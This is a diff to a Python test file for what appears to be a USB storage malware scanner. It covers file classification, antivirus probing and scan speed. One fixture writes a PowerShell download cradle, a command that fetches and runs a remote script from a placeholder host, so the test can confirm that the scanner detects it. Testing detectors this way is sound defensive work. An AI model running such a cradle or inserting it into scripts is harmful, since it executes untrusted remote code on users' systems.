@@ -1,7 +1,7 @@
 import hashlib
 import os
-from pathlib import Path
 import subprocess
+from pathlib import Path
 
 import pytest
 
@@ -119,8 +119,9 @@ def test_scan_skips_junction_to_directory(tmp_path: Path) -> None:
     (outside / "outside.txt").write_text("outside")
     junction = root / "linked-directory"
 
-    result = subprocess.run(
-        ["cmd.exe", "/c", "mklink", "/J", str(junction), str(outside)],
+    cmd_exe = Path(os.environ.get("SYSTEMROOT", r"C:\Windows")) / "System32" / "cmd.exe"
+    result = subprocess.run(  # noqa: S603
+        [str(cmd_exe), "/c", "mklink", "/J", str(junction), str(outside)],
         capture_output=True,
         check=False,
         text=True,
@@ -189,6 +190,7 @@ def test_details_fit_device_event_without_schema_change(tmp_path: Path) -> None:
 def test_entropy_magic_metadata_and_risk_scoring(tmp_path: Path) -> None:
     import os as _os
     import struct
+
     from usb_analyzer.storage_scanner.analyzer import (
         FLAG_EXTENSION_MISMATCH,
         FLAG_HIGH_ENTROPY,
@@ -227,7 +229,7 @@ def test_entropy_magic_metadata_and_risk_scoring(tmp_path: Path) -> None:
     assert set(by_path) == {"invoice.pdf", "notes.txt", "payload.bin", "photo.png"}
 
     # Clean file
-    assert by_path["notes.txt"].md5 == hashlib.md5(clean.read_bytes()).hexdigest()
+    assert by_path["notes.txt"].md5 == hashlib.md5(clean.read_bytes(), usedforsecurity=False).hexdigest()
     assert by_path["notes.txt"].file_type == "Text / Document"
     assert by_path["notes.txt"].risk_score < 20
     assert by_path["notes.txt"].risk_level == "clean"
@@ -272,4 +274,117 @@ def test_winerror_225_virus_quarantine_produces_critical_finding(monkeypatch, tm
     assert res.files[0].path == "real_virus.exe"
     assert res.files[0].flags == ("os_detected_malware",)
     assert res.files[0].risk_level == "critical"
+    assert res.files[0].classification == "confirmed_malicious"
+    assert res.files[0].confidence == "high"
     assert res.errors[0]["threat"] == "antivirus_quarantined_by_os"
+
+
+def test_evidence_based_classification_and_confidence(tmp_path: Path) -> None:
+    from usb_analyzer.storage_scanner.signatures import SignatureEngine
+
+    # 1. Benign document -> informational
+    (tmp_path / "notes.txt").write_text("Quarterly budget summary.\naction = allow\n", encoding="utf-8")
+
+    # 2. Standalone risky extension -> low_suspicious (NOT confirmed_malicious)
+    (tmp_path / "tool.exe").write_bytes(b"plain non-malicious placeholder bytes")
+
+    # 3. Standalone high entropy blob -> low_suspicious (NOT confirmed_malicious)
+    (tmp_path / "random.bin").write_bytes(bytes(range(256)) * 16)
+
+    # 4. Macro AutoExec inside .docm -> medium_suspicious (NEVER confirmed_malicious)
+    (tmp_path / "report.docm").write_bytes(b"Sub AutoOpen()\nMsgBox \"Hello\"\nEnd Sub\n")
+
+    # 5. Critical PowerShell download cradle -> confirmed_malicious
+    (tmp_path / "evil.ps1").write_text(
+        "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://example.invalid/x.ps1')",
+        encoding="utf-8",
+    )
+
+    res = scan_path(tmp_path, signature_engine=SignatureEngine())
+    by_path = {f.path: f for f in res.files}
+
+    assert by_path["notes.txt"].classification == "informational"
+    assert by_path["notes.txt"].confidence == "low"
+
+    assert by_path["tool.exe"].classification == "low_suspicious"
+    assert by_path["tool.exe"].confidence == "low"
+
+    assert by_path["random.bin"].classification == "low_suspicious"
+    assert by_path["random.bin"].confidence == "low"
+
+    assert by_path["report.docm"].classification == "medium_suspicious"
+    assert by_path["report.docm"].confidence == "medium"
+    assert by_path["report.docm"].classification != "confirmed_malicious"
+
+    assert by_path["evil.ps1"].classification == "confirmed_malicious"
+    assert by_path["evil.ps1"].confidence == "high"
+    assert any(m["rule"] == "PowerShell_Download_Cradle" for m in by_path["evil.ps1"].yara_matches)
+
+
+def test_probe_antivirus_capabilities_honest_states(monkeypatch, tmp_path: Path) -> None:
+    from types import SimpleNamespace
+
+    from usb_analyzer.storage_scanner import analyzer as analyzer_mod
+
+    # 1. Windows with MpCmdRun.exe present and WinDefend RUNNING -> AVAILABLE
+    fake_mp = tmp_path / "MpCmdRun.exe"
+    fake_mp.write_bytes(b"")
+    monkeypatch.setattr(analyzer_mod, "_is_windows_host", lambda: True)
+    monkeypatch.setattr(analyzer_mod, "_find_windows_defender_cli", lambda: fake_mp)
+    monkeypatch.setattr(
+        analyzer_mod.subprocess,
+        "run",
+        lambda *_a, **_kw: SimpleNamespace(returncode=0, stdout="STATE : 4  RUNNING\n"),
+    )
+    cap = analyzer_mod.probe_antivirus_capabilities()
+    assert cap["status"] == "AVAILABLE"
+    assert cap["integrated_in_scan_pipeline"] is False
+
+    # 2. Windows with MpCmdRun.exe present and WinDefend STOPPED -> INACTIVE
+    monkeypatch.setattr(
+        analyzer_mod.subprocess,
+        "run",
+        lambda *_a, **_kw: SimpleNamespace(returncode=0, stdout="STATE : 1  STOPPED\n"),
+    )
+    assert analyzer_mod.probe_antivirus_capabilities()["status"] == "INACTIVE"
+
+    # 3. Windows with no MpCmdRun.exe -> UNAVAILABLE
+    monkeypatch.setattr(analyzer_mod, "_find_windows_defender_cli", lambda: None)
+    assert analyzer_mod.probe_antivirus_capabilities()["status"] == "UNAVAILABLE"
+
+    # 4. Linux clamscan present vs missing
+    monkeypatch.setattr(analyzer_mod, "_is_windows_host", lambda: False)
+    monkeypatch.setattr(
+        analyzer_mod.shutil,
+        "which",
+        lambda name: "/usr/bin/clamscan" if name == "clamscan" else None,
+    )
+    assert analyzer_mod.probe_antivirus_capabilities()["status"] == "AVAILABLE"
+
+    monkeypatch.setattr(
+        analyzer_mod.shutil,
+        "which",
+        lambda name: "/usr/bin/clamdscan" if name == "clamdscan" else None,
+    )
+    assert analyzer_mod.probe_antivirus_capabilities()["status"] == "INACTIVE"
+
+    monkeypatch.setattr(analyzer_mod.shutil, "which", lambda _name: None)
+    assert analyzer_mod.probe_antivirus_capabilities()["status"] == "UNAVAILABLE"
+
+
+def test_scan_path_10mb_throughput_under_one_second(tmp_path: Path) -> None:
+    import time
+
+    from usb_analyzer.storage_scanner.signatures import SignatureEngine
+
+    payload = (tmp_path / "blob_10mb.bin")
+    payload.write_bytes(os.urandom(10 * 1024 * 1024))
+    (tmp_path / "notes.txt").write_text("action = allow\nbenign data\n", encoding="utf-8")
+
+    engine = SignatureEngine()
+    t0 = time.perf_counter()
+    result = scan_path(tmp_path, signature_engine=engine)
+    elapsed = time.perf_counter() - t0
+
+    assert len(result.files) == 2
+    assert elapsed < 1.0, f"10 MB scan_path took {elapsed:.3f}s (expected < 1.0s)"
